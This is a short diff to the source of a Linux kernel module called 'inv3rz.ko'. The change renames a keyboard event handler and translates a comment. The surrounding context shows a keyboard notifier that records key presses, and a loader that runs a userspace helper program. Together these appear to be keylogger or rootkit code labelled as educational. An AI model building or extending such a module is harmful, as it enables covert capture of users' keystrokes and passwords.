@@ -82,7 +82,7 @@ MODULE_DESCRIPTION("Educational purposes inv3rz.ko");
 
 static struct notifier_block teclado_nb;
 
-// Mapa básico de teclas comunes
+// Bassic keyboard maping
 static const char *key_names[256] = {
     [KEY_A] = "A", [KEY_B] = "B", [KEY_C] = "C", [KEY_D] = "D",
     [KEY_E] = "E", [KEY_F] = "F", [KEY_G] = "G", [KEY_H] = "H",
@@ -100,7 +100,7 @@ static const char *key_names[256] = {
     [KEY_LEFTALT] = "ALT", [KEY_RIGHTALT] = "ALT", [KEY_CAPSLOCK] = "CAPSLOCK"
 };
 
-static int teclado_evento(struct notifier_block *nblock, unsigned long code, void *_param) {
+static int key_event(struct notifier_block *nblock, unsigned long code, void *_param) {
     struct keyboard_notifier_param *param = _param;
 
     if (code == KBD_KEYCODE && param->down) {
@@ -138,7 +138,7 @@ static int __init inv3rz_loader(void) {
     ret = call_usermodehelper(argv[0], argv, envp, UMH_WAIT_PROC);
 
     // Registro de teclado
-    teclado_nb.notifier_call = teclado_evento;
+    teclado_nb.notifier_call = key_event;
     register_keyboard_notifier(&teclado_nb);
 
     return 0;
